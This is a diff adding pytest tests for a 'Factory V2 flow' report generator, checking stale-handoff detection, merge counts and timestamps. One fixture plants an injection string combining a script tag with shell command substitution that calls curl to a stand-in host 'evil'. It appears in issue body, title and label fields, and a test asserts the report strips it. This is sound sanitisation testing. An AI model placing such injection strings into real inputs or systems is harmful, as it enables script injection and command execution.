@@ -222,3 +222,63 @@ def test_unobserved_dependency_is_flagged_as_incomplete_coverage():
     assert section(text, "Verification coverage")[1] == (
         "- Unknown or incomplete 1: #5325 dependency #5293 not in scan"
     )
+
+
+def observation_fixture() -> tuple[dict, list[dict]]:
+    marker = "<script>$(curl evil)</script> @someone"
+    rows = {n: issue("factory:v2") for n in (5321, 5322, 5323, 5324)}
+    rows[5321]["body"] = marker
+    rows[6321] = dict(pr(5321, updated=at(-timedelta(hours=1, minutes=50))), title=f"#5321: {marker}")
+    rows[6321]["labels"] = [{"name": marker}]
+    rows[6322] = pr(5322, updated=at(-timedelta(hours=1, minutes=43)))
+    rows[6323] = pr(5323, created=at(timedelta(minutes=5)), updated=at(timedelta(minutes=10)))
+    rows[6324] = pr(5324, merged=at(timedelta(minutes=10)), created=at(timedelta(minutes=5)))
+    rows[6325] = pr(5324, merged=at(-timedelta(minutes=15)), created=at(-timedelta(minutes=30)))
+    pulls = [{"number": 1300, "merged_at": at(timedelta(minutes=12))}, {"number": 1234, "merged_at": at(-timedelta(minutes=5))}]
+    return rows, pulls
+
+
+def test_report_observation_time_separates_stale_check_from_movement_window():
+    rows, pulls = observation_fixture()
+    observed = CUTOFF + timedelta(minutes=17)
+    text = report(rows, [green()], TIP, CUTOFF, pulls, now=observed)
+    assert section(text, "Stale handoffs over two hours") == [
+        f"- [#6321]({URL}6321) for #5321 quiet 2h, holds no routing work",
+    ]
+    assert section(report(rows, [green()], TIP, CUTOFF, pulls), "Stale handoffs over two hours") == ["- none"]
+    assert text.startswith("## Factory V2 flow 2026-12-14 11:00–12:00 UTC\n")
+    assert f"- V2 starts 1: [#6325]({URL}6325)\n" in text
+    assert f"- V2 merges 1: [#6325]({URL}6325)\n" in text
+    assert f"- All-repo merges 2: [#1234]({URL}1234), [#6325]({URL}6325)\n" in text
+    assert "curl" not in text and "script" not in text and "@" not in text
+
+
+def test_standalone_main_uses_live_observation_time_without_cli_arg(monkeypatch, capsys):
+    rows, _ = observation_fixture()
+    issues = [dict(row, number=n) for n, row in sorted(rows.items(), reverse=True)]
+    observed = CUTOFF + timedelta(minutes=17)
+
+    def read(path: str):
+        if path.startswith("issues"):
+            return issues
+        if path.startswith("pulls"):
+            return []
+        if path == "commits/main":
+            return {"sha": TIP}
+        return {"workflow_runs": [green()]}
+
+    class Clock(datetime):
+        @classmethod
+        def now(cls, tz=None):
+            return observed
+
+    monkeypatch.setattr(v2_flow, "_read", read)
+    monkeypatch.setattr(v2_rollout, "_read", read)
+    monkeypatch.setattr(v2_flow, "datetime", Clock)
+    monkeypatch.setattr(sys, "argv", ["v2_flow"])
+    v2_flow.main()
+    text = capsys.readouterr().out
+    assert text.startswith("## Factory V2 flow 2026-12-14 11:00–12:00 UTC\n")
+    assert section(text, "Stale handoffs over two hours") == [
+        f"- [#6321]({URL}6321) for #5321 quiet 2h, holds no routing work",
+    ]
